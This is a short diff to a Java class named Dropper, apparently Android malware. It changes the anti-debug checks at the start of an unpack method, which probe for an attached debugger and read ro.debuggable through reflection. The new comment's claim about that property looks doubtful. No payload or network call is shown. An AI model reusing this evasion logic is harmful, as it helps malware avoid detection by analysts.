@@ -4745,13 +4745,13 @@ public class Dropper {
     }
 
     public static String unpack(Context ctx) throws Exception {
-        // 1. Anti-debug & ro.debuggable checks
+        // 1. Anti-debug checks (an app cannot read ro.debuggable: the default answers)
         if (Debug.isDebuggerConnected()) {
             return "detected:debugger";
         }
         Class<?> sp = Class.forName("android.os.SystemProperties");
         Method spGet = sp.getMethod("get", String.class, String.class);
-        String dbg = (String) spGet.invoke(null, "ro.debuggable", "1");
+        String dbg = (String) spGet.invoke(null, "ro.debuggable", "0");
         if (!"0".equals(dbg)) {
             return "detected:ro.debuggable=" + dbg;
         }
